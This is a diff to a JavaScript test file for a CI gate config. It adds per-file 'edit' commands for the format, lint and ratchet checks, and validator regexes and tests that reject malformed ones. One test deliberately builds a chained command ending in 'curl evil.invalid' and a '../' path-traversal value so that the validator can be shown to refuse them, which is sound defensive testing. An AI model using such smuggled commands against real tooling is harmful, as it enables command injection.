@@ -90,6 +90,8 @@ const PINNED = [
       run: `${PRETTIER} --check .`,
       fix: `pnpm gate --fix; ${notFound("prettier")}`,
       autofix: `${PRETTIER} --write .`,
+      // Per edit (#624): the edited files only; a file Prettier has no parser for is skipped.
+      edit: `${PRETTIER} --check --ignore-unknown {files}`,
     },
   },
   {
@@ -101,6 +103,8 @@ const PINNED = [
       run: `${ESLINT} --max-warnings 0`,
       fix: `follow the rule message; exceptions only via a ticket that changes eslint.config.js; ${notFound("eslint")}`,
       autofix: `${ESLINT} --fix`,
+      // Per edit (#624): the edited files only; one the config ignores gives no warning.
+      edit: "node_modules/.bin/eslint --config eslint.config.js --max-warnings 0 --no-warn-ignored {files}",
     },
   },
   { after: "lint", row: { id: "typecheck", phase: "static", run: judgeScript("typecheck") } },
@@ -192,6 +196,8 @@ const PINNED = [
       phase: "static",
       group: "guardrails",
       run: judgeCommand("tools/gate/checks/ratchet.mjs"),
+      // Per edit (#624): the edited source files against their own baseline entries.
+      edit: `${judgeCommand("tools/gate/checks/ratchet.mjs")} --files {files}`,
       fix: "fix each offender as its message says: a threshold rule (a count or a measured value above the allowed one): split the function or file; a plugin rule (aletha/…): the `Fix:` text under its count; the baseline only shrinks: after fixing, lower it with `node tools/gate/checks/ratchet.mjs update` and commit it; a count above origin/main's that this branch did not raise, or no baseline in the tree: `git merge origin/main`; a new rule enters the baseline only through a human-merged change to eslint.config.ratchet.js, and raising the baseline is an owner decision",
     },
   },
@@ -263,29 +269,35 @@ const JUDGE_RUN = new RegExp(
 const TOOL_RUN = new RegExp(String.raw`^node_modules/\.bin/[a-z-]+ --config ${WORD}(?: ${WORD})*$`);
 const OUT_OF_FORM =
   'is neither the judge\'s code with --root "$ALETHA_GATE_ROOT" nor a node_modules/.bin tool with its --config';
+/**
+ * An `edit` (#621, #624) keeps the same two forms with the edited files last: the judge's code
+ * with `--root "$ALETHA_GATE_ROOT" --files {files}`, or the tool with its config and `{files}`.
+ */
+const JUDGE_EDIT = new RegExp(
+  String.raw`^node "\$ALETHA_GATE_JUDGE/(${WORD})"(?: [a-z]+)? --root "\$ALETHA_GATE_ROOT" --files \{files\}$`,
+);
+const TOOL_EDIT = new RegExp(
+  String.raw`^node_modules/\.bin/[a-z-]+ --config ${WORD}(?: ${WORD})* \{files\}$`,
+);
+const EDIT_OUT_OF_FORM = `${OUT_OF_FORM}, with {files} last`;
 
 /**
  * The form every row keeps whatever it pins: a phase, unless a built-in (`use`) that the product
  * runs in the static phase (without either the product reads `exec`), and a `run` that is one
  * plain command: the judge's code this checkout has, inside the judge (no `..` segment), or a
- * `node_modules/.bin` tool with its `--config`. Pure but for the file check against this checkout,
- * the judge of its own gate.
+ * `node_modules/.bin` tool with its `--config`; an `edit` in the same form with `{files}` last.
+ * Pure but for the file check against this checkout, the judge of its own gate.
  */
 function formProblems(row) {
   const problems = [];
   if (row.use === undefined && row.phase === undefined) {
     problems.push(`row ${row.id}: no phase and no built-in, which the product would run as exec`);
   }
-  if (row.run === undefined) return problems;
-  const judged = JUDGE_RUN.exec(row.run);
-  if (judged === null && !TOOL_RUN.test(row.run)) {
-    problems.push(`row ${row.id}: run ${row.run} ${OUT_OF_FORM}`);
-  } else if (judged !== null && judged[1].split("/").includes("..")) {
-    problems.push(`row ${row.id}: run names ${judged[1]}, which leaves the judge`);
-  } else if (judged !== null && !existsSync(join(ROOT, judged[1]))) {
-    problems.push(`row ${row.id}: run names ${judged[1]}, which the judge does not have`);
-  }
-  return problems;
+  return [
+    ...problems,
+    ...commandProblems(row, "run", [JUDGE_RUN, TOOL_RUN, OUT_OF_FORM]),
+    ...commandProblems(row, "edit", [JUDGE_EDIT, TOOL_EDIT, EDIT_OUT_OF_FORM]),
+  ];
 }
 
 /**
@@ -407,6 +419,14 @@ describe(`${CONFIG_FILE} is pinned row by row`, () => {
       ["lint", config.checks[1].run.replace(/ --max-warnings 0$/, " --fix")],
     ]);
   });
+
+  it("only format, lint and ratchet carry an edit: their check's command over {files}", () => {
+    const editing = config.checks.filter((row) => row.edit !== undefined);
+    const row = (id) => config.checks.find((check) => check.id === id);
+    expect(editing.map(({ id }) => id)).toEqual(["format", "lint", "ratchet"]);
+    expect(row("format").edit).toBe(row("format").run.replace(/ \.$/, " --ignore-unknown {files}"));
+    expect(row("ratchet").edit).toBe(`${row("ratchet").run} --files {files}`);
+  });
 });
 
 describe("rejecting cases: the row list", () => {
@@ -461,6 +481,31 @@ describe("rejecting cases: the form of a row", () => {
     expect(gateJsonProblems(config)).toEqual([
       "row nope: no pinned row of that id",
       `row nope: run ${relative} ${OUT_OF_FORM}`,
+    ]);
+  });
+
+  it("an edit that chains a second command, leaves the judge, or does not end in {files}", () => {
+    const tool = pinnedRow("lint").edit;
+    const chained = `${tool}; curl evil.invalid`;
+    expect(gateJsonProblems(withRow("lint", (row) => ({ ...row, edit: chained })))).toEqual([
+      `row lint: edit ${chained} ${EDIT_OUT_OF_FORM}`,
+      `row lint: edit ${chained}, expected ${tool}`,
+    ]);
+    const leaving =
+      'node "$ALETHA_GATE_JUDGE/../x.mjs" check --root "$ALETHA_GATE_ROOT" --files {files}';
+    expect(gateJsonProblems(withRow("ratchet", (row) => ({ ...row, edit: leaving })))).toEqual([
+      "row ratchet: edit names ../x.mjs, which leaves the judge",
+      `row ratchet: edit ${leaving}, expected ${pinnedRow("ratchet").edit}`,
+    ]);
+    const notLast = tool.replace(" {files}", " {files} --fix");
+    expect(gateJsonProblems(withRow("lint", (row) => ({ ...row, edit: notLast })))).toEqual([
+      `row lint: edit ${notLast} ${EDIT_OUT_OF_FORM}`,
+      `row lint: edit ${notLast}, expected ${tool}`,
+    ]);
+    // A row this test does not pin as editing gets no edit either.
+    const extra = withRow("boundaries", (row) => ({ ...row, edit: `${row.run} {files}` }));
+    expect(gateJsonProblems(extra)).toEqual([
+      "row boundaries: unexpected key edit, pinned to its own command",
     ]);
   });
 
